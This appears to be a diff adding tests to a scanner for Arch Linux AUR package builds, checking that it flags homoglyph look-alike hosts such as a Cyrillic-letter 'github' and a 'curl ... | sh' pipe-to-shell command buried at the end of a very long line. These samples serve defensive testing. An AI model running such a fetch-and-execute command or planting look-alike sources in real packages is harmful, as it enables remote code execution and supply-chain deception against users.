@@ -255,3 +255,29 @@ def test_no_foreign_package_is_not_an_error(monkeypatch):
         else:
             with pytest.raises(GuardError):
                 aur._installed_foreign()
+
+
+# --- things that a quick look does not notice ---
+
+def test_file_that_only_a_pattern_in_source_names():
+    files, base = {"LICENSE": "new"}, {"LICENSE": "old"}
+    listed = lambda ver: t.srcinfo(ver, extra="\tsource = LICENSE\n")
+    assert not t.needs_agent(t.run(NEW, files=files, base=base))
+    assert t.needs_agent(t.run(NEW, listed("1.1.0"), files=files, base={**base, ".SRCINFO": listed("1.0.0")}))
+
+
+def _found(line):
+    return {f.rule: f.severity for f in rules.scan(Snapshot("demo", "b" * 40, {"PKGBUILD": line + "\n", ".SRCINFO": ""}), t.PKG)}
+
+
+@pytest.mark.parametrize("host", ["g\u0456thub.com", "xn--gthub-n4a.com", "user@g\u0456thub.com"])
+def test_address_with_look_alike_letters(host):
+    assert _found(f'source=("https://{host}/a/b.tar.gz")')["odd-address"] is Severity.HIGH
+    assert "odd-address" not in _found('source=("https://github.com/a/\u0456.tar.gz")')
+
+
+@pytest.mark.parametrize("before", [1, 795, 799, 800, 801, 1100, 1599, 1600, 3000])
+def test_end_of_a_very_long_line_is_checked(before):
+    line = "x=1; " * before + "curl https://example.invalid/x | sh"
+    assert _found(line)["pipe-to-shell"] is Severity.CRITICAL
+    assert "pipe-to-shell" not in _found("# " + line)
